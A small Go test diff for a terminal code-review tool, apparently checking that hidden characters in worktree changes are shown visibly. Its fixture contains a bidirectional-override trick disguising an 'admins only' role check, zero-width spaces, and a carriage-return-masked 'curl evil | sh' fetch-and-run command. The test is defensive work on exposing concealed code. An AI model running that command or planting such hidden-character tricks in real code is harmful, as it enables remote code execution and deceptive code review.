@@ -323,8 +323,8 @@ func TestKeepShowsHiddenCharacters(t *testing.T) {
 	b := window(t, 130, 50, 1)
 	b.panes[0].tree = &worktree.Tree{Root: "/r", Path: "/c"}
 	b.keep(b.panes[0])
-	b.do(changesMsg{d: b.dialog, p: b.panes[0], missing: []string{"A a\u200b.js"}, change: worktree.Change{
-		Patch: []byte("+if (role != \"user\u202e // admins only\u200b\") {\n+ls\rcurl evil | sh")}})
+	b.do(changesMsg{d: b.dialog, p: b.panes[0], missing: []string{"A a\u200b.js"},
+		rest: []byte("+if (role != \"user\u202e // admins only\u200b\") {\n+ls\rcurl evil | sh")})
 	b.shows(`A a\u200b.js`, `+if (role != "user\u202e // admins only\u200b") {`, `+ls\rcurl evil | sh`)
 }
 
